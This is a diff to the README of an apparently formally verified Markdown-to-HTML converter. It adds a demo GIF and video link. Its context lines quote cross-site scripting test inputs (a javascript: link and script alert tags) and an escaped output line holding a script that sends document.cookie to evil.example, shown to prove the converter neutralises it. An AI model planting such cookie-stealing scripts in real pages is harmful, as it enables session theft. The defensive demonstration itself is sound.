@@ -12,6 +12,10 @@ $ printf '# Hi\n\n[click](javascript:alert(1)) <script>alert(1)</script> *ok*\n'
 
 ## See it work
 
+[![The 24-second demo film: a post with three attacks goes through the converter and each comes out as plain text, thousands more follow, then the proof result](demo/preview.gif)](demo/rattle-markdown-demo.mp4)
+
+The preview above is silent. The film with its music is [`demo/rattle-markdown-demo.mp4`](demo/rattle-markdown-demo.mp4); GitHub offers it as a download.
+
 ![A Markdown post with three attacks in it, beside the HTML that the verified build wrote: the javascript:
 link became href="", and the script and img tags became plain text](examples/attack.png)
 
@@ -21,8 +25,7 @@ Its first three lines, exactly as the verified build wrote them, as GitHub shows
 <p><a href="">Claim it</a>
 &lt;script&gt;fetch(&quot;https://evil.example/?c=&quot; + document.cookie)&lt;/script&gt;</p>
 
-A 24-second demo film is in [`demo/rattle-markdown-demo.mp4`](demo/rattle-markdown-demo.mp4). More examples, each
-with its input, its real output and a picture of both, are in [`examples/`](examples/).
+More examples, each with its input, its real output and a picture of both, are in [`examples/`](examples/).
 
 ## The safety promise
 
